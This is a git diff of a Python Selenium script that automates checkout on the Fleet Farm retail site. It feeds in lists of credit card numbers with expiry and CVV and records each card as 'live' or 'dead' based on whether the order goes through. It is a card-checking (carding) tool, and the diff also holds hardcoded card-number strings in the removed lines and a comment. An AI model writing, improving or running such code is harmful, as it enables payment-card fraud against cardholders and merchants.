@@ -179,7 +179,8 @@ def tiempoelemento_id(driver,by):
 
 def restart(driver):
      global cont
-     cont=1
+     global num
+     cont=0
      driver.close()
      driver.quit()
      sleep(1)
@@ -213,7 +214,7 @@ def load():
     options.add_argument("--window-size=1920,1080")
     options.add_argument("--blink-settings=imagesEnabled=false")
     options.add_argument("--incognito")
-    #options.set_headless()
+    options.set_headless()
     driver = webdriver.Chrome(options=options)
     driver.get("https://www.fleetfarm.com/category/pets-wild-bird/pet-lovers-accessories/_/N-2347514962#/category/pets-wild-bird/pet-lovers-accessories/_/N-2347514962?null&Ns=sku.activePrice|0&_=1604088799734&Nrpp=48")
     sleep(1)
@@ -245,7 +246,7 @@ def load():
                 sel2=Select(driver.find_element_by_id("product-size"))
                 sel2.select_by_index(1)
                 sleep(2)
-            if(tiempoelemento_id(driver,"//*[@id='add-to-cart-form']/div[3]/a")):
+            if(tiempoelemento(driver,"//*[@id='add-to-cart-form']/div[3]/a")):
                 click_xpath(driver,"//*[@id='add-to-cart-form']/div[3]/a")
                 sleep(2)
                 if(iselementpresent(driver,"//*[@id='bopis-modal']/div[2]/div[1]/div/div/div[1]/h2")):
@@ -276,7 +277,7 @@ def load():
                         if(tiempoelemento_name(driver,"method-submit")):
                             click_name(driver,"method-submit")
                             sleep(1)
-                            if(tiempoelemento(driver,"card-type")):
+                            if(tiempoelemento_name(driver,"card-type")):
                                 pagar(driver)
                             else:
                                 restart(driver)
@@ -312,7 +313,7 @@ def load2(driver):
         sys.exit(1)
 
 
-    driver = webdriver.Chrome(options=options)
+    
     driver.get("https://www.fleetfarm.com/category/pets-wild-bird/pet-lovers-accessories/_/N-2347514962#/category/pets-wild-bird/pet-lovers-accessories/_/N-2347514962?null&Ns=sku.activePrice|0&_=1604088799734&Nrpp=48")
     sleep(1)
    
@@ -343,12 +344,12 @@ def load2(driver):
                 sel2=Select(driver.find_element_by_id("product-size"))
                 sel2.select_by_index(1)
                 sleep(2)
-            if(tiempoelemento_id(driver,"//*[@id='add-to-cart-form']/div[3]/a")):
+            if(tiempoelemento(driver,"//*[@id='add-to-cart-form']/div[3]/a")):
                 click_xpath(driver,"//*[@id='add-to-cart-form']/div[3]/a")
                 sleep(2)
                 if(iselementpresent(driver,"//*[@id='bopis-modal']/div[2]/div[1]/div/div/div[1]/h2")):
                     if(elementdisplayed(driver,"//*[@id='bopis-modal']/div[2]/div[1]/div/div/div[1]/h2")):
-                        restart(driver)
+                        load2(driver)
                 
                 driver.get("https://www.fleetfarm.com/checkout/cart.jsp")
                 sleep(2)
@@ -374,7 +375,7 @@ def load2(driver):
                         if(tiempoelemento_name(driver,"method-submit")):
                             click_name(driver,"method-submit")
                             sleep(1)
-                            if(tiempoelemento(driver,"card-type")):
+                            if(tiempoelemento_name(driver,"card-type")):
                                 pagar(driver)
                             else:
                                 restart(driver)
@@ -400,90 +401,96 @@ def sumNum():
     num+=1
 
 def pagar(driver):
+
     try:
-       print(data[num])
-       contcc=0
-       while contcc==0:
-           resp=estadocc(data[num])
-           if(resp==False):
-               sumNum()
-           else:
-               contcc=1
-       if(num>=len(data)):
-           sys.exit(1)
-       if num<len(data):
-           if cont<20:
-               datos = data[num].split('|')
-               cc=datos[0]
-               mes=datos[1]
-               anio=datos[2]
-               ccv=datos[3]
-               sleep(1)
 
-               typecard="";
+        print(data[num])
+        contcc=0
+        while contcc==0:
 
-               if str(cc[0]=="4"):
-                   typecard="visa"
-               if str(cc[0]=="5"):
-                  typecard="masterCard"
-               if str(cc[0]=="6"):
-                  typecard="discover"
-               if str(cc[0]=="3"):
-                  typecard="americanExpress"
+            resp=estadocc(data[num])
+            if(resp==False):
+                sumNum()
+            else:
+                contcc=1
+        if(num>=len(data)):
+            sys.exit(1)
+        if num<len(data):
+
+            if cont<20:
+                datos = data[num].split('|')
+                cc=datos[0]
+                mes=datos[1]
+                anio=datos[2]
+                ccv=datos[3]
+                sleep(1)
+                typecard=""
+
+                if str(cc[0])=="4":
+                    typecard="visa"
+                if str(cc[0])=="5":
+                    typecard="masterCard"
+                if str(cc[0])=="6":
+                    typecard="discover"
+                if str(cc[0])=="3":
+                    typecard="americanExpress"
+
+                Select(driver.find_element_by_name("card-type")).select_by_value(typecard)
+                sleep(0.5)
+                send_keys_name(driver,"card-number",cc)
+                sleep(0.5)
+                if cont==0:
+                    send_keys_name(driver,"name",first_name+ " "+last_name)
+                    sleep(0.3)
+                Select(driver.find_element_by_name("month")).select_by_value(mes)
+                sleep(0.3)
+                Select(driver.find_element_by_name("year")).select_by_value(anio)
+                sleep(0.3)
+
+                if(cont==0):
+
+                    if(len(ccv.lstrip())==3):
+                        send_keys_name(driver,"cvv","000")
+                    if(len(ccv.lstrip())==4):
+                        send_keys_name(driver,"cvv","0000")
+                else:
+                    if(len(ccv.lstrip())==3):
+
+                        send_keys_name(driver,"cvv","000"+Keys.ENTER)
+                    if(len(ccv.lstrip())==4):
+
+                        send_keys_name(driver,"cvv","0000"+Keys.ENTER)
+
+                sleep(0.5)
+                if(cont==0):
+                    send_keys_name(driver,"email",correo+Keys.ENTER)
+                    sleep(1)
+                sleep(0.5)
+
+                if(tiempoelemento_id(driver,"commit-order")):
+                    click_id(driver,"commit-order")
+                    sleep(0.5)
+                else:
+                        restart(driver)
 
 
-               Select(driver.find_element_by_name("card-type")).select_by_value(typecard)
-               sleep(0.5)
-               send_keys_name(driver,"card-number",cc)
-               sleep(0.5)
-               if num==0:
-                   send_keys_name(driver,"name",first_name+ " "+last_name)
-                   sleep(0.3)
-               Select(driver.find_element_by_name("month")).select_by_value(mes)
-               sleep(0.3)
-               Select(driver.find_element_by_name("year")).select_by_value(anio)
-               sleep(0.3)
+                sleep(2)
 
-               if(num==0):
-                   if(len(ccv)==3):
-                       send_keys_name(driver,"cvv","000")
-                   if(len(ccv)==4):
-                       send_keys_name(driver,"cvv","0000")
-                   else:
-                       if(len(ccv)==3):
-                           send_keys_name(driver,"cvv","000"+Keys.ENTER)
-                       if(len(ccv)==4):
-                           send_keys_name(driver,"cvv","0000"+Keys.ENTER)
-               sleep(0.5)
-               if(num==0):
-                   send_keys_name(driver,"email",correo+Keys.ENTER)
-                   sleep(1)
-               sleep(0.5)
-
-               if(tiempoelemento_id(driver,"commit-order")):
-                   click_id(driver,"commit-order")
-                   sleep(0.5)
-               else:
+                if confirmar(driver):
+                    updatecc(data[num],"live")
+                    print("live "+str(data[num]))
+                    sum()
                     restart(driver)
-
-
-               sleep(2)
-
-               if confirmar(driver):
-                   updatecc(data[num],"live")
-                   print("live "+str(data[num]))
-                   sum()
-                   restart(driver)
-               else:
-                   updatecc(data[num],"dead")
-                   print("dead "+str(data[num]))
-                   sum()
-                   pagar(driver)
-                   
-           else:
-               restart(driver)
-       else:
-           sys.exit(1)
+                else:
+                    updatecc(data[num],"dead")
+                    print("dead "+str(data[num]))
+                    sum()
+                    pagar(driver)
+                    
+            else:
+                restart(driver)
+        else:
+            sys.exit(1)
 
     except Exception as ex:
         print(str(ex))
@@ -491,10 +498,10 @@ def pagar(driver):
 
 
 def confirmar(driver):
+
     estado = ""
     resp = False
     tiempo = 0
-
     while estado=="":
         if tiempo<30:
             if iselementpresent(driver,"//*[@id='submitOrderForm']/div[1]/p"):
@@ -511,6 +518,7 @@ def confirmar(driver):
         tiempo=tiempo+1
 
     if estado=="dead":
+
         click_xpath(driver,"//*[@id='submitOrderForm']/div[2]/a")
         sleep(0.5)
         if(tiempoelemento_name(driver,"method-submit")):
@@ -539,8 +547,8 @@ def confirmar(driver):
 
 
 try:
-    #data = (sys.argv[1])
-    data="[ 5154515271944860|08|2022|209 , 5154515271946428|08|2022|350 , 5154515271944118|08|2022|885 ]"
+    data = (sys.argv[1])
+    #data="[ 4838430002463114|02|2023|536 , 5154515271946428|08|2022|350 , 5154515271944118|08|2022|885 ]"
    
 
 except:
